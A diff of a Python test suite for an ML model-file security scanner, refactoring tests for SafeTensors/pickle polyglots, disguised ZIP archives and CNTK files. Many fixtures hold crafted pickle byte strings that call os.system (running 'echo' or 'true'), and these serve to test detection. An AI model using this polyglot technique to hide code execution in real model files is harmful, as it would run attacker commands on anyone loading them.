@@ -117,7 +117,12 @@ from tests.helpers.file_creators import (
 from tests.helpers.file_creators import (
     write_truncated_ordered_hf_tokenizer_json as _write_truncated_ordered_hf_tokenizer_json,
 )
-from tests.helpers.scanners import install_zip_open_failure, scan_with_whitelisted_finding, without_keras_zip_scanner
+from tests.helpers.scanners import (
+    assert_incomplete_messagepack,
+    install_zip_open_failure,
+    scan_with_whitelisted_finding,
+    without_keras_zip_scanner,
+)
 from tests.helpers.tar import add_tar_bytes
 from tests.helpers.tensorflow import _build_malicious_tf_savedmodel, _require_tf_protos, build_malicious_tf_metagraph
 
@@ -405,22 +410,6 @@ def _valid_elf64_header() -> bytes:
     return bytes(header)
 
 
-def _write_streamed_hf_tokenizer_json(path: Path, *, padding_size: int) -> Path:
-    path.parent.mkdir(parents=True, exist_ok=True)
-    with path.open("w", encoding="utf-8") as handle:
-        handle.write(
-            '{"version":"1.0","added_tokens":[],"model":{"type":"BPE","vocab":{"hello":0},"merges":[]},"padding":"'
-        )
-        chunk = "x" * (1024 * 1024)
-        remaining = padding_size
-        while remaining:
-            current = min(remaining, len(chunk))
-            handle.write(chunk[:current])
-            remaining -= current
-        handle.write('"}')
-    return path
-
-
 def test_multi_file_directory_scan_shares_one_pickle_source_snapshot(
     tmp_path: Path,
     monkeypatch: pytest.MonkeyPatch,
@@ -565,52 +554,25 @@ def _build_printable_ascii_protobuf_candidate_route() -> bytes:
     return (b"B" + bytes([len(field_payload)]) + field_payload) * 4097
 
 
-def _build_large_text_owner_text(line: str = "Ġtoken token\n") -> str:
-    """Build deterministic text above the binary-routing fast path."""
-    repeat_count = (3 * 1024 * 1024) // len(line.encode("utf-8")) + 1
-    return "#version: 0.2\n" + line * repeat_count
-
-
-def _write_pickle_safetensors_polyglot(path: Path, header_length: int) -> None:
-    """Write a valid SafeTensors file whose bytes are also a dangerous pickle."""
-    pickle_tail = b"\n0cos\nsystem\n(Vecho modelaudit-polyglot\ntR."
-    metadata = json.dumps(
-        {
-            "tensor": {
-                "dtype": "U8",
-                "shape": [len(pickle_tail)],
-                "data_offsets": [0, len(pickle_tail)],
-            }
-        },
-        separators=(",", ":"),
-    ).encode()
-    assert len(metadata) <= header_length
-    path.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + pickle_tail
-    )
-
-
-def _write_safetensors_pickle_tail(
+def _write_padded_safetensors(
     path: Path,
     header_length: int,
-    pickle_tail: bytes,
+    data: bytes,
     *,
     custom_metadata: dict[str, str] | None = None,
 ) -> None:
     header: dict[str, Any] = {
         "t": {
             "dtype": "U8",
-            "shape": [len(pickle_tail)],
-            "data_offsets": [0, len(pickle_tail)],
+            "shape": [len(data)],
+            "data_offsets": [0, len(data)],
         }
     }
     if custom_metadata is not None:
         header["__metadata__"] = custom_metadata
     metadata = json.dumps(header, separators=(",", ":")).encode()
     assert len(metadata) <= header_length
-    path.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + pickle_tail
-    )
+    path.write_bytes(struct.pack("<Q", header_length) + metadata.ljust(header_length) + data)
 
 
 def _write_oversized_pickle_safetensors_polyglot(path: Path, opcode: bytes) -> None:
@@ -2897,34 +2859,29 @@ def _mark_zip_entries_encrypted(path: Path) -> None:
 
 
 def _assert_system_pickle_detected(result: ScanResult, entry_name: str) -> None:
-    """Assert a nested pickle finding points at the expected ZIP entry."""
     assert any(
         issue.rule_code == "S201"
+        and issue.severity == IssueSeverity.CRITICAL
         and issue.details.get("zip_entry") == entry_name
-        and any(global_name in issue.message.lower() for global_name in _SYSTEM_GLOBAL_NAMES)
+        and issue.details.get("associated_global") in _SYSTEM_GLOBAL_NAMES
         for issue in result.issues
-    ), f"Expected S201 finding for {entry_name}, got: {[(i.location, i.message, i.details) for i in result.issues]}"
-
-
-def _assert_pickle_format_detection(path: Path, expected: str) -> None:
-    assert file_detection.detect_file_format(str(path)) == expected
-    assert file_detection.detect_file_format_from_magic(str(path)) == expected
-    assert file_detection.detect_file_format_for_skip_filter(str(path)) == expected
+    ), f"Expected critical system call in {entry_name}, got {result.issues}"
 
 
 def _assert_system_pickle_routing(path: Path, config: dict[str, Any]) -> None:
-    _assert_pickle_format_detection(path, "pickle")
+    _assert_file_format_routes(path, "pickle")
     result = scan_file(str(path), config=config)
     assert result.scanner_name == "pickle"
     _assert_system_pickle_issue(result)
 
 
 def _assert_system_pickle_issue(result: ScanResult) -> None:
-    """Assert a pickle finding identifies the dangerous system global."""
     assert any(
-        issue.rule_code == "S201" and any(global_name in issue.message.lower() for global_name in _SYSTEM_GLOBAL_NAMES)
+        issue.rule_code == "S201"
+        and issue.severity == IssueSeverity.CRITICAL
+        and issue.details.get("associated_global") in _SYSTEM_GLOBAL_NAMES
         for issue in result.issues
-    ), f"Expected S201 system finding, got: {[(i.location, i.message, i.details) for i in result.issues]}"
+    ), f"Expected critical system finding, got: {[(i.location, i.message, i.details) for i in result.issues]}"
 
 
 def _mock_sharded_scan_result(bytes_scanned: int, *, missing_shards: int = 0) -> ScanResult:
@@ -4319,11 +4276,12 @@ def test_directory_scan_content_hash_excludes_files_skipped_by_total_size_limit(
     assert result.success is False
 
 
-def test_scan_file_detects_malicious_zip_with_misleading_extension(tmp_path: Path) -> None:
-    disguised_zip = tmp_path / "payload.jpg"
-    _create_misnamed_zip(disguised_zip, {"payload.pkl": _build_malicious_pickle()})
+@pytest.mark.parametrize("suffix", [".jpg", ".bin"])
+def test_generic_zip_with_misleading_suffix_reports_system_call(tmp_path: Path, suffix: str) -> None:
+    path = tmp_path / f"payload{suffix}"
+    _create_misnamed_zip(path, {"payload.pkl": _build_malicious_pickle()})
 
-    result = scan_file(str(disguised_zip))
+    result = scan_file(str(path))
 
     assert result.scanner_name == "zip"
     _assert_system_pickle_detected(result, "payload.pkl")
@@ -4811,15 +4769,14 @@ def test_scan_file_routes_pickle_safetensors_polyglot_to_pickle(
     header_length: int,
 ) -> None:
     polyglot = tmp_path / "payload.unknown"
-    _write_pickle_safetensors_polyglot(polyglot, header_length)
-
+    _write_padded_safetensors(polyglot, header_length, b"\n0cos\nsystem\n(Vecho modelaudit-polyglot\ntR.")
     _assert_system_pickle_routing(polyglot, {"scanners": ["pickle"], "cache_enabled": False})
 
 
 @pytest.mark.parametrize("header_length", [63362, 133508, 492424])
 def test_scan_file_reports_pickle_extension_in_safetensors_length(tmp_path: Path, header_length: int) -> None:
     path = tmp_path / "model.safetensors"
-    _write_safetensors_pickle_tail(path, header_length, bytes(4))
+    _write_padded_safetensors(path, header_length, bytes(4))
     assert file_detection.detect_file_format(str(path)) == "safetensors"
 
     result = scan_file(str(path), config={"cache_scan_results": False})
@@ -4843,32 +4800,17 @@ def test_safetensors_pickle_overlap_rejects_impossible_memo_index(sample: bytes)
 
 
 def test_scan_file_routes_safetensors_pickle_operand_crossing_short_probe(tmp_path: Path) -> None:
-    pickle_tail = (b"A" * file_detection.PROTO0_1_MAX_PROBE_BYTES) + b"\n0cos\nsystem\n(Vtrue\ntR."
-    header_length = ord("V")
-    metadata = json.dumps(
-        {
-            "tensor": {
-                "dtype": "U8",
-                "shape": [len(pickle_tail)],
-                "data_offsets": [0, len(pickle_tail)],
-            }
-        },
-        separators=(",", ":"),
-    ).encode()
-    assert len(metadata) <= header_length
-    polyglot = tmp_path / "truncated-operand.unknown"
-    polyglot.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + pickle_tail
-    )
-
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
+    tail = (b"A" * file_detection.PROTO0_1_MAX_PROBE_BYTES) + b"\n0cos\nsystem\n(Vtrue\ntR."
+    path = tmp_path / "truncated-operand.unknown"
+    _write_padded_safetensors(path, ord("V"), tail)
+    _assert_system_pickle_routing(path, {"cache_enabled": False})
 
 
 def test_scan_file_routes_security_pickle_in_complete_frame(tmp_path: Path) -> None:
     pickle_body = b"cos\nsystem\n(Vtrue\ntR."
     pickle_tail = b"\n0\x95" + struct.pack("<Q", len(pickle_body)) + pickle_body
     polyglot = tmp_path / "framed-pickle.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
+    _write_padded_safetensors(polyglot, ord("V"), pickle_tail)
 
     _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
 
@@ -4885,7 +4827,7 @@ def test_scan_file_routes_frame_spanning_binbytes_safetensors_collision_to_pickl
         + b"CD0cos\nsystem\n(Vtrue\ntR."
     )
     polyglot = tmp_path / "frame-spanning-binbytes.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
+    _write_padded_safetensors(polyglot, ord("V"), pickle_tail)
 
     _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
 
@@ -4906,39 +4848,33 @@ def test_scan_file_keeps_reached_pickle_security_signal_after_late_error(
 ) -> None:
     pickle_tail = b"\n0cos\nsystem\n(Vtrue\ntR" + invalid_suffix
     polyglot = tmp_path / "late-error.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
-
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
-
-
-def test_scan_file_routes_security_pickle_in_follow_on_stream(tmp_path: Path) -> None:
-    pickle_tail = b"\n0N." + b"cos\nsystem\n(Vtrue\ntR."
-    polyglot = tmp_path / "follow-on-stream.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
+    _write_padded_safetensors(polyglot, ord("V"), pickle_tail)
 
     _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
 
 
 def test_scan_file_routes_follow_on_pickle_using_persistent_memo(tmp_path: Path) -> None:
     first_stream = b"\n0\x8c\x02os\x94\x8c\x06system\x94N."
-    second_stream = b"h\x00h\x01\x93(X\x04\x00\x00\x00true\x85R."
+    second_stream = b"h\x00h\x01\x93X\x04\x00\x00\x00true\x85R."
     polyglot = tmp_path / "persistent-memo.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), first_stream + second_stream)
+    _write_padded_safetensors(polyglot, ord("V"), first_stream + second_stream)
 
-    _assert_pickle_format_detection(polyglot, "pickle")
+    _assert_file_format_routes(polyglot, "pickle")
 
     result = scan_file(str(polyglot), config={"cache_enabled": False})
 
     assert result.scanner_name == "pickle"
-    assert any(issue.rule_code in {"S201", "S205"} for issue in result.issues)
+    assert any(
+        issue.rule_code in {"S201", "S205"} and issue.severity == IssueSeverity.CRITICAL for issue in result.issues
+    )
 
 
 def test_scan_file_routes_empty_module_stack_global_safetensors_collision_to_pickle(tmp_path: Path) -> None:
     pickle_tail = b"\n0U\x00U\x06system\x93(Vtrue\ntR."
     polyglot = tmp_path / "empty-module-stack-global.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
+    _write_padded_safetensors(polyglot, ord("V"), pickle_tail)
 
-    _assert_pickle_format_detection(polyglot, "pickle")
+    _assert_file_format_routes(polyglot, "pickle")
 
     result = scan_file(str(polyglot), config={"cache_enabled": False})
 
@@ -4951,65 +4887,30 @@ def test_scan_file_routes_empty_module_stack_global_safetensors_collision_to_pic
     )
 
 
-def test_scan_file_keeps_empty_bytes_stack_global_safetensors_collision_clean(tmp_path: Path) -> None:
-    _assert_empty_stack_global_collision_clean(
-        tmp_path, ("empty-bytes-stack-global.unknown"), (b"\n0C\x00\x8c\x02os\x93.")
-    )
-
-
-def test_scan_file_routes_security_pickle_after_early_frame_stop(tmp_path: Path) -> None:
-    framed_benign_stream = b"\x95" + struct.pack("<Q", 20) + b"N." + (b"\x00" * 18)
-    pickle_tail = b"\n0" + framed_benign_stream + b"cos\nsystem\n(Vtrue\ntR."
-    polyglot = tmp_path / "post-frame-stream.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
-
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
-
-
-def test_scan_file_routes_security_pickle_after_valid_list_setitem(tmp_path: Path) -> None:
-    _assert_safetensors_pickle_stack_routing(
-        tmp_path, (b"\n0]NaK\x00Ns0cos\nsystem\n(Vtrue\ntR."), ("list-setitem.unknown")
-    )
-
-
-def test_scan_file_routes_security_pickle_after_memoized_list_mutation(tmp_path: Path) -> None:
-    _assert_safetensors_pickle_stack_routing(
-        tmp_path, (b"\n0]\x94Na0h\x00K\x00Ns0cos\nsystem\n(Vtrue\ntR."), ("memoized-list-mutation.unknown")
-    )
-
-
-def test_scan_file_routes_security_pickle_after_boolean_list_index(tmp_path: Path) -> None:
-    _assert_safetensors_pickle_stack_routing(
-        tmp_path, (b"\n0]Na\x89Ns0cos\nsystem\n(Vtrue\ntR."), ("boolean-list-index.unknown")
-    )
-
-
 @pytest.mark.parametrize(
-    "pickle_tail",
-    [b"\n0Ncos\nsystem\n.", b"\n0}q\x000Nq\x000cos\nsystem\n."],
-    ids=["residual-stack", "memo-overwrite"],
+    "prefix",
+    [
+        pytest.param(b"N.", id="follow-on-stream"),
+        pytest.param(b"\x95" + struct.pack("<Q", 20) + b"N." + bytes(18), id="early-stop-in-first-frame"),
+        pytest.param(b"]NaK\x00Ns0", id="valid-list-setitem"),
+        pytest.param(b"]\x94Na0h\x00K\x00Ns0", id="memoized-list-mutation"),
+        pytest.param(b"]Na\x89Ns0", id="boolean-list-index"),
+        pytest.param(b"N" + (b"2\x86" * 25) + b"p0\n0(g0\nNd0", id="hashable-tuple-alias"),
+        pytest.param(b"NNb", id="none-state-build"),
+    ],
 )
-def test_scan_file_routes_cpython_valid_safetensors_pickle_overlap(
-    tmp_path: Path,
-    pickle_tail: bytes,
-) -> None:
-    header_length = ord("V")
-    metadata = json.dumps(
-        {
-            "tensor": {
-                "dtype": "U8",
-                "shape": [len(pickle_tail)],
-                "data_offsets": [0, len(pickle_tail)],
-            }
-        },
-        separators=(",", ":"),
-    ).encode()
-    polyglot = tmp_path / "cpython-valid-overlap.unknown"
-    polyglot.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + pickle_tail
-    )
+def test_scan_file_finds_system_call_after_pickle_stack_operations(tmp_path: Path, prefix: bytes) -> None:
+    path = tmp_path / "stack.unknown"
+    # V reads the entire SafeTensors header as UNICODE. The newline and POP discard that value.
+    _write_padded_safetensors(path, ord("V"), b"\n0" + prefix + b"cos\nsystem\n(Vtrue\ntR.")
+    _assert_system_pickle_routing(path, {"cache_enabled": False})
 
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
+
+@pytest.mark.parametrize("prefix", [b"N", b"}q\x000Nq\x000"], ids=["residual-stack", "memo-overwrite"])
+def test_scan_file_finds_system_reference_after_valid_pickle_stack_operations(tmp_path: Path, prefix: bytes) -> None:
+    path = tmp_path / "reference.unknown"
+    _write_padded_safetensors(path, ord("V"), b"\n0" + prefix + b"cos\nsystem\n.")
+    _assert_system_pickle_routing(path, {"cache_enabled": False})
 
 
 def test_scan_file_routes_binpersid_safetensors_polyglot_to_pickle(tmp_path: Path) -> None:
@@ -5018,7 +4919,7 @@ def test_scan_file_routes_binpersid_safetensors_polyglot_to_pickle(tmp_path: Pat
     polyglot = tmp_path / "persistent-id.unknown"
     polyglot.write_bytes(prefix + b"{}" + (b" " * (header_length - 2)))
 
-    _assert_pickle_format_detection(polyglot, "pickle")
+    _assert_file_format_routes(polyglot, "pickle")
 
     result = scan_file(
         str(polyglot),
@@ -5029,88 +4930,37 @@ def test_scan_file_routes_binpersid_safetensors_polyglot_to_pickle(tmp_path: Pat
     assert any(issue.rule_code == "S212" for issue in result.issues)
 
 
+def _assert_clean_safetensors(path: Path) -> None:
+    _assert_file_format_routes(path, "safetensors")
+    result = scan_file(str(path), config={"cache_enabled": False})
+    assert result.scanner_name == "safetensors"
+    assert result.success is True
+    assert not result.issues
+
+
 @pytest.mark.parametrize(
     "header_length",
     [0x2E51, 0x2E52, 0x2E62, 0x2E81, 0x2E92, 0x2E93],
     ids=["binpersid", "reduce", "build", "newobj", "newobj-ex", "stack-global"],
 )
-def test_scan_file_keeps_stack_invalid_pickle_shaped_safetensors_clean(
-    tmp_path: Path,
-    header_length: int,
-) -> None:
-    metadata = b'{"tensor":{"dtype":"U8","shape":[1],"data_offsets":[0,1]}}'
-    metadata += b" " * (header_length - len(metadata))
-    safetensors_path = tmp_path / "stack-invalid-pickle-shape.unknown"
-    safetensors_path.write_bytes(struct.pack("<Q", header_length) + metadata + b"\x00")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+def test_scan_file_keeps_stack_invalid_pickle_shaped_safetensors_clean(tmp_path: Path, header_length: int) -> None:
+    path = tmp_path / "stack-invalid.unknown"
+    _write_padded_safetensors(path, header_length, b"\x00")
+    _assert_clean_safetensors(path)
 
 
 def test_scan_file_keeps_large_aligned_safetensors_header_collision_clean(tmp_path: Path) -> None:
-    header_length = 80
-    data_length = file_detection.PROTO0_1_MAX_PROBE_BYTES + 4096
-    metadata = json.dumps(
-        {
-            "tensor": {
-                "dtype": "U8",
-                "shape": [data_length],
-                "data_offsets": [0, data_length],
-            }
-        },
-        separators=(",", ":"),
-    ).encode()
-    assert len(metadata) <= header_length
-    safetensors_path = tmp_path / "aligned-header.unknown"
-    safetensors_path.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + bytes(data_length)
-    )
-
-    _assert_file_format_routes(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+    path = tmp_path / "aligned-header.unknown"
+    _write_padded_safetensors(path, 80, bytes(file_detection.PROTO0_1_MAX_PROBE_BYTES + 4096))
+    _assert_clean_safetensors(path)
 
 
-@pytest.mark.parametrize(
-    "pickle_body",
-    [b"cos\nsystem\n.", b"cos\nsystem\nN."],
-    ids=["balanced-stack", "residual-stack"],
-)
-def test_scan_file_keeps_truncated_frame_safetensors_collision_clean(
-    tmp_path: Path,
-    pickle_body: bytes,
-) -> None:
-    pickle_tail = b"\n0\x95" + struct.pack("<Q", 1_000_000) + pickle_body
-    header_length = ord("V")
-    metadata = json.dumps(
-        {
-            "tensor": {
-                "dtype": "U8",
-                "shape": [len(pickle_tail)],
-                "data_offsets": [0, len(pickle_tail)],
-            }
-        },
-        separators=(",", ":"),
-    ).encode()
-    safetensors_path = tmp_path / "truncated-frame.unknown"
-    safetensors_path.write_bytes(
-        struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + pickle_tail
-    )
-
-    _assert_file_format_routes(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+@pytest.mark.parametrize("stack", [b"", b"N"], ids=["balanced-stack", "residual-stack"])
+def test_scan_file_keeps_truncated_frame_safetensors_collision_clean(tmp_path: Path, stack: bytes) -> None:
+    path = tmp_path / "truncated-frame.unknown"
+    tail = b"\n0\x95" + struct.pack("<Q", 1_000_000) + b"cos\nsystem\n" + stack + b"."
+    _write_padded_safetensors(path, ord("V"), tail)
+    _assert_clean_safetensors(path)
 
 
 def test_scan_file_routes_executable_nested_frame_safetensors_collision_to_pickle(tmp_path: Path) -> None:
@@ -5119,7 +4969,7 @@ def test_scan_file_routes_executable_nested_frame_safetensors_collision_to_pickl
         b"\n0\x95" + struct.pack("<Q", 20) + b"\x95" + struct.pack("<Q", len(pickle_body)) + pickle_body + bytes(32)
     )
     safetensors_path = tmp_path / "nested-frame.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, ord("V"), pickle_tail)
+    _write_padded_safetensors(safetensors_path, ord("V"), pickle_tail)
 
     _assert_system_pickle_routing(safetensors_path, {"cache_enabled": False})
 
@@ -5137,9 +4987,9 @@ def test_scan_file_routes_large_safetensors_pickle_from_declared_frame_end(tmp_p
         + b"cos\nsystem\n."
     )
     polyglot = tmp_path / "large-frame-end.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
+    _write_padded_safetensors(polyglot, ord("V"), pickle_tail)
 
-    _assert_pickle_format_detection(polyglot, "pickle")
+    _assert_file_format_routes(polyglot, "pickle")
 
     result = scan_file(str(polyglot), config={"cache_enabled": False})
 
@@ -5148,12 +4998,6 @@ def test_scan_file_routes_large_safetensors_pickle_from_declared_frame_end(tmp_p
         issue.details.get("pickle_rule_code") == "DANGEROUS_GLOBAL"
         and issue.details.get("associated_global") == "os.system"
         for issue in result.issues
-    )
-
-
-def test_scan_file_keeps_failed_pickle_load_with_memo_safetensors_collision_clean(tmp_path: Path) -> None:
-    _assert_empty_stack_global_collision_clean(
-        tmp_path, ("failed-load-with-memo.unknown"), (b"\n0]q\x00acos\nsystem\n.")
     )
 
 
@@ -5198,14 +5042,6 @@ def test_pickle_tuple_hashability_is_cached_across_opcodes() -> None:
     assert len(budget.hashability_cache) == 1
 
 
-def test_scan_file_routes_hashable_tuple_alias_pickle_overlap(tmp_path: Path) -> None:
-    pickle_tail = b"\n0N" + (b"2\x86" * 25) + b"p0\n0(g0\nNd0cos\nsystem\n(Vtrue\ntR."
-    polyglot = tmp_path / "tuple-alias-pickle.unknown"
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
-
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
-
-
 @pytest.mark.parametrize("header_length", [ord("F"), ord("S")], ids=["invalid-float", "invalid-string"])
 def test_scan_file_keeps_invalid_long_line_operand_safetensors_collision_clean(
     tmp_path: Path,
@@ -5213,97 +5049,50 @@ def test_scan_file_keeps_invalid_long_line_operand_safetensors_collision_clean(
 ) -> None:
     pickle_tail = (b"A" * file_detection.PROTO0_1_MAX_PROBE_BYTES) + b"\n0cos\nsystem\n(Vignored\ntR."
     safetensors_path = tmp_path / "invalid-line-operand.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, header_length, pickle_tail)
+    _write_padded_safetensors(safetensors_path, header_length, pickle_tail)
 
-    _assert_file_format_routes(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
-
-
-def test_scan_file_keeps_semantically_invalid_pickle_prefix_safetensors_clean(tmp_path: Path) -> None:
-    pickle_tail = b"\n0\x96" + struct.pack("<Q", 1) + b"x" + b"M\x00\x01a0cos\nsystem\n(Vtrue\ntR."
-    safetensors_path = tmp_path / "invalid-bytearray-append.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, ord("V"), pickle_tail)
-
-    _assert_pickle_format_detection(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
-
-
-def test_scan_file_keeps_unhashable_pickle_dict_key_safetensors_clean(tmp_path: Path) -> None:
-    pickle_tail = b"\n0}]Ns0cos\nsystem\n(Vtrue\ntR."
-    safetensors_path = tmp_path / "unhashable-dict-key.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, ord("V"), pickle_tail)
-
-    _assert_pickle_format_detection(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+    _assert_clean_safetensors(safetensors_path)
 
 
 @pytest.mark.parametrize(
-    "pickle_tail",
-    [b"\n0(2cos\nsystem\n(Vtrue\ntR.", b"\n0(\x85cos\nsystem\n(Vtrue\ntR."],
-    ids=["dup-mark", "tuple1-mark"],
+    "prefix",
+    [
+        pytest.param(b"\x96" + struct.pack("<Q", 1) + b"xM\x00\x01a0", id="invalid-bytearray-append"),
+        pytest.param(b"}]Ns0", id="unhashable-dict-key"),
+        pytest.param(b"(2", id="dup-mark"),
+        pytest.param(b"(\x85", id="tuple1-mark"),
+    ],
 )
-def test_scan_file_keeps_unexpected_pickle_mark_safetensors_clean(
-    tmp_path: Path,
-    pickle_tail: bytes,
+def test_scan_file_keeps_safetensors_clean_when_invalid_stack_prevents_system_call(
+    tmp_path: Path, prefix: bytes
 ) -> None:
-    safetensors_path = tmp_path / "unexpected-pickle-mark.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, ord("V"), pickle_tail)
-
-    _assert_pickle_format_detection(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+    path = tmp_path / "unreachable.unknown"
+    _write_padded_safetensors(path, ord("V"), b"\n0" + prefix + b"cos\nsystem\n(Vtrue\ntR.")
+    _assert_clean_safetensors(path)
 
 
 @pytest.mark.parametrize(
-    "pickle_body",
-    [b"NNR.", b"NN\x93.", b"N)\x81.", b"N}b.", b"(No."],
-    ids=["reduce", "stack-global", "newobj", "build", "obj"],
+    "body",
+    [
+        pytest.param(b"NNR.", id="reduce"),
+        pytest.param(b"NN\x93.", id="stack-global"),
+        pytest.param(b"N)\x81.", id="newobj"),
+        pytest.param(b"N}b.", id="build"),
+        pytest.param(b"(No.", id="obj"),
+        pytest.param(b"C\x00\x8c\x02os\x93.", id="empty-bytes-stack-global"),
+        pytest.param(b"]q\x00acos\nsystem\n.", id="failed-load-with-memo"),
+    ],
 )
-def test_scan_file_keeps_known_type_invalid_pickle_safetensors_clean(
-    tmp_path: Path,
-    pickle_body: bytes,
-) -> None:
-    safetensors_path = tmp_path / "known-type-invalid-pickle.unknown"
-    _write_safetensors_pickle_tail(safetensors_path, ord("V"), b"\n0" + pickle_body)
-
-    _assert_pickle_format_detection(safetensors_path, "safetensors")
-
-    result = scan_file(str(safetensors_path), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
-
-
-def test_scan_file_routes_none_state_build_safetensors_overlap_to_pickle(tmp_path: Path) -> None:
-    _assert_safetensors_pickle_stack_routing(
-        tmp_path, (b"\n0NNbcos\nsystem\n(Vtrue\ntR."), ("none-state-build-pickle.unknown")
-    )
+def test_scan_file_keeps_safetensors_clean_when_pickle_has_invalid_operands(tmp_path: Path, body: bytes) -> None:
+    path = tmp_path / "invalid-operands.unknown"
+    _write_padded_safetensors(path, ord("V"), b"\n0" + body)
+    _assert_clean_safetensors(path)
 
 
 def test_scan_file_merges_safetensors_findings_for_pickle_overlap(tmp_path: Path) -> None:
     pickle_tail = b"\n0cos\nsystem\n(Vtrue\ntR."
     polyglot = tmp_path / "metadata-and-pickle.unknown"
-    _write_safetensors_pickle_tail(
+    _write_padded_safetensors(
         polyglot,
         0x0156,
         pickle_tail,
@@ -5535,7 +5324,7 @@ def test_nested_scan_merges_safetensors_findings_for_gzip_overlap(tmp_path: Path
 
 def test_outer_safetensors_analysis_not_suppressed_by_child_metadata(tmp_path: Path) -> None:
     child = tmp_path / "child.unknown"
-    _write_safetensors_pickle_tail(
+    _write_padded_safetensors(
         child,
         0x0156,
         b"\n0cbuiltins\nset\n.",
@@ -5855,7 +5644,7 @@ def test_scan_file_routes_protocolless_binary_pickle_extension_opcodes(
     disguised_pickle = tmp_path / "payload.jpg"
     disguised_pickle.write_bytes(payload)
 
-    _assert_pickle_format_detection(disguised_pickle, "pickle")
+    _assert_file_format_routes(disguised_pickle, "pickle")
 
     result = scan_file(str(disguised_pickle), config={"cache_scan_results": False})
 
@@ -5905,7 +5694,7 @@ def test_scan_file_does_not_route_protocolless_binary_pickle_scalar_near_match(
     payload = _build_protocolless_binary_benign_scalar_pickle()
     near_match.write_bytes(payload[:-1] if truncate_stop else payload)
 
-    _assert_pickle_format_detection(near_match, "unknown")
+    _assert_file_format_routes(near_match, "unknown")
 
     result = scan_file(str(near_match), config={"cache_scan_results": False})
 
@@ -6122,59 +5911,57 @@ def test_scan_file_preserves_foreign_findings_in_flax_content_overlap(tmp_path: 
     assert result.bytes_scanned == payload.stat().st_size
 
 
-def test_scan_file_prefers_strict_cntk_owner_over_inconclusive_flax_probe(tmp_path: Path) -> None:
-    payload = tmp_path / "bounded-cntk.jpg"
-    _write_malicious_cntk(payload)
-    payload.write_bytes(payload.read_bytes() + (b" safe " * (2 * FLAX_MSGPACK_STRUCTURE_READ_BYTES)))
+def test_cntk_and_flax_limits_preserve_reachable_cntk_threat(tmp_path: Path) -> None:
+    path = tmp_path / "bounded-cntk.jpg"
+    _write_malicious_cntk(path)
+    # Empty MessagePack arrays exhaust the node budget before CNTK's 10 MiB byte limit.
+    with path.open("ab") as stream:
+        stream.write(b"\x90" * (10 * 1024 * 1024))
 
-    _assert_file_format_routes(payload, "cntk")
-
-    result = scan_file(str(payload), config={"cache_scan_results": False})
+    _assert_file_format_routes(path, "cntk")
+    result = scan_file(str(path), config={"cache_enabled": False})
 
     assert result.scanner_name == "cntk"
     assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "cntk_bounded_read_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
+    assert {"cntk_bounded_read_incomplete", "flax_msgpack_routing_incomplete"} <= set(
+        result.metadata["scan_outcome_reasons"]
+    )
     assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
+    assert any(issue.rule_code == "S501" and issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
 
 
-def test_scan_file_preserves_inconclusive_flax_outcome_under_strict_cntk_owner(tmp_path: Path) -> None:
+@pytest.mark.parametrize("archived", [False, True], ids=["direct", "zip-member"])
+def test_incomplete_flax_probe_in_cntk_is_attributed_to_member_and_blocks_success(
+    tmp_path: Path, archived: bool
+) -> None:
